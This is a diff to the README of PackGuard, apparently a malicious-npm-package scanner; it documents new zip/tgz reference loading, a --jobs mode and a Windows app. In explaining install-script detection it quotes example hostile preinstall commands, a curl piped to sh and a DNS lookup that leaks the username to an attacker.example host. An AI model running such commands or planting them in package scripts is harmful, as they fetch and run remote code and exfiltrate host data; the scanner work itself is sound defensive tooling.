@@ -57,6 +57,11 @@ PackGuard/
 │   ├── jsscope.c / .h          # Which declaration each name in the syntax tree belongs to
 │   ├── jsconst.c / .h          # Constant JavaScript values: strings, numbers and their arithmetic
 │   ├── manifest.c / .h         # Install scripts (preinstall, install, postinstall) from package.json
+│   ├── archive.c / .h          # Files of zips and npm package files, in folder-walk order, in memory
+│   ├── zip.c, tgz.c            # Zip (classic encryption) and tar/gzip readers
+│   ├── inflate.c / .h          # Deflate and CRC-32
+│   ├── jobs.c / .h             # The JSON lines of --jobs
+│   ├── message.c / .h          # Error messages and loading progress
 │   ├── report.c / .h           # JSON output per package
 │   ├── platform.c / .h         # Threads, directory walk, clock (POSIX and Win32)
 │   ├── packguard.manifest      # Windows: UTF-8 code page, long paths
@@ -66,7 +71,7 @@ PackGuard/
 ├── stage 2 LLM Model/          # Stage 2: ModernBERT fine-tuning, 8-bit ONNX export, installer, filter CLI
 │   ├── v1/                     # Baseline training and export scripts
 │   └── v2/                     # Recommended model, installer and stage2_filter.py
-├── frontend/                   # Rust CLI/TUI wrapper around the C scanner, runs stage 2 with --stage2
+├── frontend/                   # The Windows app (Rust, GPUI): runs the C scanner and stage 2, with installer
 ├── data/v1/malware_js_*.zip    # v1 malware set, 16 encrypted zips, see dataset_index.md
 ├── data/v2/malware_js_*.zip    # v2 malware set (install scripts, tuned ratio), 16 encrypted zips
 ├── tests/                      # Test inputs and outputs, one folder per function
@@ -158,10 +163,12 @@ build/packguard [--mode known|new] [-j threads] [-p candidates] [-m bytes] [-M b
                 [-c 0|1|2] [-n 0|1] [-e 0|1|2] [-x 0|1] [-t threshold] [-s script_threshold] \
                 [-u norm_threshold] [-B benign_dir] [-q candidates] [-g margin] [-G norm_margin] \
                 [-k groups] [-C calibration.json] [-a ast_threshold] [--clean off|only|both] \
-                [--script-rule 0|1] [-o report.json | -d report_dir] <reference_dir> <package_path>...
+                [--script-rule 0|1] [--ref-zip path]... [--benign-zip path]... [--zip-password text] \
+                [-o report.json | -d report_dir | --jobs] <reference_dir> <package_path>...
 build/packguard calibrate [-B benign_dir] [--sample n] [--seed s] [--recall-tolerance points] \
                 [--ast 0|1] [--alarm-tolerance points] [-j threads] [--packages file.csv] \
-                [--clean off|only|both] [-o calibration.json] <reference_dir>
+                [--clean off|only|both] [--ref-zip path]... [--benign-zip path]... \
+                [--zip-password text] [-o calibration.json] <reference_dir>
 build/packguard clean <file>
 ```
 
@@ -190,6 +197,11 @@ build/packguard clean <file>
 | `--script-rule` | `1` also flags a package whose install scripts combine network use with reading the host or environment, running a command, encoding or a sensitive path, and adds `primitive_score`, `primitive_flagged` and `primitive_hits` for them (default `0`; `1` in `--mode known` since v16, where `--script-rule 0` after `--mode` turns it off). Needs `--mode known` or `-t`; `--mode new` always does this, and for JavaScript too. See [`experiments/v16/`](experiments/v16/README.md) |
 | `-o` | Write the report of a single package to a file (default: stdout) |
 | `-d` | Write one report per package to `report_dir/<package folder>.json` |
+| `--ref-zip` / `--benign-zip` | Read the malware / benign references from this zip file, or from every `.zip` of this folder, in place of `<reference_dir>` / `-B`. Repeatable. Nothing is unpacked to disk, and the reports are the same as from a folder with the same files. See [`docs/folder-layout.md`](docs/folder-layout.md#or-read-the-zips-directly-without-unpacking) |
+| `--zip-password` | Password of those zips (default `infected`) |
+| `--jobs` | Load the references once, then read one package path per line from standard input until it closes. Every report, and all progress and errors, go to standard output as one JSON object per line ([`src/jobs.h`](src/jobs.h) lists them). The app uses this |
+
+A package path may be a folder, a file, or an npm package as `.tgz`, which is read in memory.
 
 The references are loaded and their C(x) cached once, then every package is scanned in turn, so many packages per run is much faster than one run per package. Byte-identical reference chunks are scored once: v1 has 190,939 chunks but only 69,249 distinct ones, and this never changes a score. Exit status is 0 on success, 1 if any package failed and 2 for a usage error.
 
@@ -205,21 +217,15 @@ The references are loaded and their C(x) cached once, then every package is scan
 
 **Repeat collapsing.** With `-x 1`, the normalised view drops every block (cut after each `}` and before each `function`) of 16 or more bytes that occurs 3 or more times in the file, in references and targets alike. Template-generated filler such as inserted dead functions disappears, so padding no longer hides a small malicious file inside a big window. With `-n 1` the report also lists `normalized_chunks`: every normalised chunk with its length, malware and benign distances and verdict.
 
-**Rust CLI/TUI.** [`frontend/`](frontend/README.md) is a small Rust wrapper. It runs the C scanner with the selected mode, reads the JSON reports, and prints a ranked table; `--tui` opens a full-screen [Cursive](https://github.com/gyscos/cursive) interface modelled on `make menuconfig` (`mconf`): terminal-default colors, a full-width menu, inverse-video selection and a key legend.
+**The app.** [`frontend/`](frontend/README.md) is a Windows window on top of the C scanner. It scans a project's `node_modules`, package folders or a package from npm by name, shows every package passing two glass gates, one per stage, and explains each verdict. It sets Stage 2 up with one click and runs it on what Stage 1 flags. It holds no detection logic of its own, reads the references from encrypted zips in memory, and never runs package code. It replaces the earlier `packguard-cli` and its terminal interface.
 
-```bash
-cd frontend
-cargo build --release
-./target/release/packguard-cli --mode new --refs <reference_dir> --scan-dir <package_dir>
-./target/release/packguard-cli --mode known --refs <reference_dir> --benign <benign_dir> --scan-dir <package_dir>
-./target/release/packguard-cli --mode known --refs <reference_dir> --benign <benign_dir> \
-    --scan-dir <package_dir> --stage2 --stage2-model "stage 2 LLM Model/v2/model_int8"
-./target/release/packguard-cli --tui --packguard ../build/packguard
+```powershell
+.\scripts\build-windows.ps1
+python scripts\build_reference_zips.py
+.\frontend\scripts\build-installer.ps1    # makes frontend\target\packguard-setup.exe
 ```
 
-The C scanner must be built first and either be on `PATH` as `packguard` (`packguard.exe` on Windows) or passed with `--packguard`. On Windows use `packguard.exe` and scan only benign code; malware stays inside WSL. The wrapper does not implement detection itself.
-
-`--stage2` sends the reports of the same run through the Python stage 2 filter (`stage 2 LLM Model/v2/stage2_filter.py`) and prints the model probability next to each stage 1 score; only packages stage 1 flagged are scored, and the final `FLAGGED` column is the stage 1 result confirmed by stage 2. Install the model once with `stage 2 LLM Model/v2/install_model.sh`; `--stage2-model` points at a different ONNX directory, `--stage2-python` at a different interpreter and `--stage2-script` at a different `stage2_filter.py`.
+On the command line, Stage 2 runs on a folder of reports: `stage2_filter.py --reports <report_dir>` ([`stage 2 LLM Model/v8/`](stage%202%20LLM%20Model/v8/)).
 
 **Install scripts.** Many malicious packages carry their whole attack in `package.json`, as a `preinstall`, `install` or `postinstall` command (`curl … | sh`, `nslookup $(whoami).attacker.example`). The scanner reads the `package.json` at the package root, keeps only those three commands, one per line, and scores that text like any other file (it appears as `package.json` in the report). A `package.json` deeper in the package is skipped, since npm never runs its scripts. Reference sets keep no `package.json`; they store the same text as `install_scripts.txt`, which the scanner reads whole.
 
